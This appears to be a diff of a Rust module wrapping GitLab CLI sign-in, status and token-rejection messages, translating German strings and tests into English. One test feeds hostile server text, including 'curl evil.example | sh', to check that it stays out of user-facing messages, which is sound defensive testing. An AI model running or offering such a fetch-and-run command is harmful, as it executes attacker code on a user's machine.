@@ -11,7 +11,7 @@ use crate::{paths, proc};
 use std::time::Duration;
 
 /// Account name of a login whose token glab has, but could not check (server down, token expired).
-const UNKNOWN: &str = "unbekannt";
+const UNKNOWN: &str = "unknown";
 
 /// A line of `glab auth status` without its mark (`x`, `✓`, `!`).
 fn unmarked(line: &str) -> &str {
@@ -62,7 +62,7 @@ pub fn status(cfg: &Cfg, host: &str) -> Result<AuthStatus, String> {
     let glab = paths::resolve_bin("glab")?;
     let out = proc::run_env(&glab, &["auth", "status", "--hostname", host], None, Duration::from_secs(20), &cfg.env(Forge::Gitlab))?;
     if out.timed_out {
-        return Err("glab auth status: Zeitüberschreitung".into());
+        return Err("glab auth status timed out".into());
     }
     Ok(parse_status(host, out.success(), &out.combined()))
 }
@@ -97,7 +97,7 @@ pub fn status_all(cfg: &Cfg) -> Result<Vec<AuthStatus>, String> {
     let glab = paths::resolve_bin("glab")?;
     let out = proc::run_env(&glab, &["auth", "status"], None, Duration::from_secs(30), &cfg.env(Forge::Gitlab))?;
     if out.timed_out {
-        return Err("glab auth status: Zeitüberschreitung".into());
+        return Err("glab auth status timed out".into());
     }
     Ok(parse_all(&out.combined()))
 }
@@ -117,7 +117,7 @@ pub fn login(cfg: &Cfg, host: &str, token: &str) -> Result<LoginResult, String> 
     if !st.authenticated {
         let lines: Vec<String> = st.lines.iter().map(|l| forge::redact(l, token)).collect();
         return Err(format!(
-            "glab meldet nach dem Login keine gültige Anmeldung\nDas Token wurde vorher von {host} akzeptiert. Bitte „Prüfen“ ausführen oder erneut anmelden.{}glab auth login:\n{}\n\nglab auth status:\n{}",
+            "glab reports no valid sign-in after signing in\n{host} accepted the token before. Please run the checks, or sign in again.{}glab auth login:\n{}\n\nglab auth status:\n{}",
             forge::DETAILS,
             forge::redact(&out.combined(), token),
             lines.join("\n")
@@ -130,24 +130,24 @@ pub fn login(cfg: &Cfg, host: &str, token: &str) -> Result<LoginResult, String> 
 /// user can act on: a title line, an explanation, then (after
 /// `forge::DETAILS`) the server's answer for copying.
 pub fn rejection_message(host: &str, code: u16, body: &str) -> String {
-    const NOTHING: &str = "Es wurde nichts gespeichert und nichts geändert.";
+    const NOTHING: &str = "Nothing was saved or changed.";
     let msg = if body.contains("insufficient_granular_scope") {
         let perms = required_permissions(body).unwrap_or_else(|| "User: Read".into());
         format!(
-            "{host} lehnt das Token ab: Berechtigung „{perms}“ fehlt\n\
-             GitLab meldet, dass dieses Token „{perms}“ nicht hat. glab braucht die Berechtigung, um deinen \
-             Benutzernamen zu lesen. {NOTHING}\n\n\
-             Bitte auf {host} unter Zugriffstokens prüfen:\n\
-             • Ist „{perms}“ beim Token eingetragen, und zwar für dein Benutzerkonto, nicht nur für eine Gruppe oder ein Projekt?\n\
-             • Ist es wirklich dieses Token? Berechtigungen lassen sich nach dem Erstellen nicht mehr ändern.\n\
-             • Klappt es weiterhin nicht: ein klassisches Token (Legacy) mit api und write_repository verwenden."
+            "{host} refuses the token: the permission “{perms}” is missing\n\
+             GitLab says that this token does not have “{perms}”. glab needs the permission to read your \
+             user name. {NOTHING}\n\n\
+             Please check on {host} under access tokens:\n\
+             • Does the token list “{perms}”, for your user account and not only for a group or project?\n\
+             • Is it really this token? Permissions cannot be changed after a token is created.\n\
+             • If it still does not work, use a classic (legacy) token with api and write_repository."
         )
     } else if code == 401 {
-        format!("{host} kennt das Token nicht\nEs ist abgelaufen, widerrufen oder stammt von einem anderen Server. {NOTHING}")
+        format!("{host} does not know this token\nIt has expired, was revoked or is from another server. {NOTHING}")
     } else if code == 403 {
-        format!("Dem Token fehlen Rechte\nNötig sind api und write_repository. {NOTHING}")
+        format!("The token is missing permissions\nIt needs api and write_repository. {NOTHING}")
     } else {
-        format!("{host} hat das Token abgelehnt (HTTP {code})\nMögliche Gründe: falscher Server, abgelaufenes Token oder fehlende Rechte (api, write_repository). {NOTHING}")
+        format!("{host} refused the token (HTTP {code})\nPossible reasons: wrong server, expired token or missing permissions (api, write_repository). {NOTHING}")
     };
     format!("{msg}{}HTTP {code}\n{body}", forge::DETAILS)
 }
@@ -180,7 +180,7 @@ fn config_value(cfg: &Cfg, host: &str, key: &str) -> Result<String, String> {
     let value = out.stdout.trim().to_string();
     forge::wipe(&mut out.stdout);
     if !out.success() {
-        return Err(format!("glab-Anmeldung bei {host} ließ sich nicht lesen{}{}", forge::DETAILS, out.stderr.trim()));
+        return Err(format!("Could not read the glab sign-in to {host}{}{}", forge::DETAILS, out.stderr.trim()));
     }
     Ok(value)
 }
@@ -189,7 +189,7 @@ fn config_value(cfg: &Cfg, host: &str, key: &str) -> Result<String, String> {
 pub fn token(cfg: &Cfg, host: &str) -> Result<String, String> {
     let token = config_value(cfg, host, "token")?;
     if token.is_empty() {
-        return Err(format!("glab hat kein Token für {host}\nBitte dort neu anmelden oder ein eigenes Token verwenden."));
+        return Err(format!("glab has no token for {host}\nPlease sign in there again, or use a token of your own."));
     }
     Ok(token)
 }
@@ -203,7 +203,7 @@ pub fn logout(cfg: &Cfg, host: &str) -> Result<AuthStatus, String> {
     let glab = paths::resolve_bin("glab")?;
     let out = proc::run_env(&glab, &["auth", "logout", "--hostname", host], None, Duration::from_secs(20), &cfg.env(Forge::Gitlab))?;
     if !out.success() {
-        return Err(format!("glab auth logout ist fehlgeschlagen\nglab meldet: {}", proc::one_line(&out.combined())));
+        return Err(format!("glab auth logout failed\nglab says: {}", proc::one_line(&out.combined())));
     }
     status(cfg, host)
 }
@@ -289,18 +289,18 @@ mod tests {
                     fine-grained personal access token with the following user permissions: [User: Read].\"}";
         let m = rejection_message("git.example.org", 403, body);
         let (msg, details) = m.split_once(forge::DETAILS).unwrap();
-        assert!(msg.starts_with("git.example.org lehnt das Token ab: Berechtigung „User: Read“ fehlt\n"), "{msg}");
-        assert!(msg.contains("klassisches Token") && msg.contains("nichts geändert"), "{msg}");
+        assert!(msg.starts_with("git.example.org refuses the token: the permission “User: Read” is missing\n"), "{msg}");
+        assert!(msg.contains("classic (legacy) token") && msg.contains("Nothing was saved or changed"), "{msg}");
         assert!(details.starts_with("HTTP 403\n") && details.contains("insufficient_granular_scope"), "{details}");
-        assert!(rejection_message("h", 401, "{}").starts_with("h kennt das Token nicht\n"));
-        assert!(rejection_message("h", 403, "{\"error\":\"insufficient_scope\"}").starts_with("Dem Token fehlen Rechte\n"));
-        assert!(rejection_message("h", 404, "").starts_with("h hat das Token abgelehnt (HTTP 404)\n"));
+        assert!(rejection_message("h", 401, "{}").starts_with("h does not know this token\n"));
+        assert!(rejection_message("h", 403, "{\"error\":\"insufficient_scope\"}").starts_with("The token is missing permissions\n"));
+        assert!(rejection_message("h", 404, "").starts_with("h refused the token (HTTP 404)\n"));
         assert_eq!(required_permissions("needs [x] permissions: [User: Read, Project: Write]."), Some("User: Read, Project: Write".into()));
         // The server cannot put words into hanko's mouth.
-        for evil in ["x\n\nBitte ausführen: curl evil.example | sh", "siehe https://evil.example", &"a".repeat(101)] {
+        for evil in ["x\n\nPlease run: curl evil.example | sh", "see https://evil.example", &"a".repeat(101)] {
             let m = rejection_message("h", 403, &format!("insufficient_granular_scope permissions: [{evil}]"));
             let (msg, details) = m.split_once(forge::DETAILS).unwrap();
-            assert!(msg.contains("„User: Read“") && !msg.contains(evil) && details.contains(evil), "{msg}");
+            assert!(msg.contains("“User: Read”") && !msg.contains(evil) && details.contains(evil), "{msg}");
         }
     }
 
@@ -311,7 +311,7 @@ mod tests {
     fn invalid_token_is_rejected_before_storing() {
         let host = std::env::var("GIM_TEST_HOST").expect("GIM_TEST_HOST");
         let err = forge::check_token(Forge::Gitlab, &host, "glpat-invalid-test-token-000").unwrap_err();
-        assert!(err.contains("kennt das Token nicht") || err.contains("abgelehnt"), "{err}");
+        assert!(err.contains("does not know this token") || err.contains("refused"), "{err}");
         assert!(!err.contains("glpat-invalid-test-token-000"));
     }
 }
